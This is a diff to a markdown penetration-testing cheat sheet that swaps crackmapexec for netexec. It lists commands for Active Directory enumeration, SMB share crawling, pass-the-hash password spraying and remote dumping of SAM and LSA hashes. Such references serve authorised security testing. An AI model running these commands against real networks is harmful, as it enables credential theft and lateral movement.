@@ -14,53 +14,53 @@ A post-exploitation tool for assessing the security of *large Active Directory n
 > https://www.netexec.wiki/
 ## Installation
 ```
-sudo apt-get -y install crackmapexec
+sudo apt-get -y install netexec
 ```
 
 ## Documentation
 **Cheatsheet:** 
-**Website:** https://web.archive.org/web/20231116172005/https://www.crackmapexec.wiki/
+**Website:** https://github.com/Pennyw0rth/NetExec
 ## Usage
 ```bash
-crackmapexec <proto> <target-ip> -u <user or userlist> -p <pass or passlist> -d .
+netexec <proto> <target-ip> -u <user or userlist> -p <pass or passlist> -d .
 ```
 
 ### User Enumeration
 We can enumerate a host for users. By targeting a Domain Controller and using credentials from a user, we can enumerate all domain users.
 ```bash
-crackmapexec smb [ip] -u [user] -p [pass] --users
+netexec smb [ip] -u [user] -p [pass] --users
 ```
 
 ### Group Enumeration
 We can also obtain the groups on a host/domain similarly to above.
 ```bash
-crackmapexec smb [ip] -u [user] -p [pass] --groups
+netexec smb [ip] -u [user] -p [pass] --groups
 ```
 
 ### Currently logged on users
 We can assert which users are currently logged in on a server
 ```shell
-crackmapexec smb [ip] -u [user] -p [pass] --loggedon-users
+netexec smb [ip] -u [user] -p [pass] --loggedon-users
 ```
 
 ### List SMB Shares
 ```bash
-crackmapexec smb [ip] -u [user] -p [pass] --shares
+netexec smb [ip] -u [user] -p [pass] --shares
 ```
 
 ### Crawl a SMB share
 This allows us to use the `spider_plus` module to crawl a share and save the results to `/tmp/cme_spider_plus/<ip>`. We can then comb through the json results and identify any files we might want to look further at (eg. ones that could contain credentials).
 ```bash
-crackmapexec smb [ip] -u [user] -p [pass] -M spider_plus --share '[shareName]'
+netexec smb [ip] -u [user] -p [pass] -M spider_plus --share '[shareName]'
 ```
 
 ### Password Spraying a domain using Pass-the-Hash
 We can perform a password spraying attack on a set of targets to see if we are able to login to any host on a subnet. 
 ```bash
-crackmapexec smb [target(s)] -u [user] -d . -H [hash]
+netexec smb [target(s)] -u [user] -d . -H [hash]
 
 # Try credentials against local administrator password on each host
-crackmapexec smb 10.129.201.0/24 -u Administrator -d . -H [administrator_hash] --local-auth
+netexec smb 10.129.201.0/24 -u Administrator -d . -H [administrator_hash] --local-auth
 ```
 The `--local-auth` can also be added if we want to attempt to login via local credentials on the host (eg. the local administrator password). 
 > If we discover systems all using the same administrator password, we could recommend the use of the [Local Administrator Password Solution (LAPS)](https://www.microsoft.com/en-us/download/details.aspx?id=46899) which randomises the local admin password and can also rotate it on fixed intervals.
@@ -68,15 +68,15 @@ The `--local-auth` can also be added if we want to attempt to login via local cr
 The `-x` flag can be used to execute a command too
 
 ### Extracting Hashes from SAM Database
-**Remote dumping** of the LSA secrets & SAM databases can also be done via tools like `crackmapexec` using a local administrator account:
+**Remote dumping** of the LSA secrets & SAM databases can also be done via tools like `netexec` using a local administrator account:
 ```bash
-$ crackmapexec smb [ip] --local-auth -u [user] -p [pass] --lsa
+$ netexec smb [ip] --local-auth -u [user] -p [pass] --lsa
 
-$ crackmapexec smb [ip] --local-auth -u [user] -p [pass] --sam
+$ netexec smb [ip] --local-auth -u [user] -p [pass] --sam
 ```
 
 ### Locating old GPP Passwords
 GPP was patched in 2014 but some systems may still have old files lying around
 ```bash
-crackmapexec smb [ip] -u [user] -p [pass] -M gpp_autologin
+netexec smb [ip] -u [user] -p [pass] -M gpp_autologin
 ```
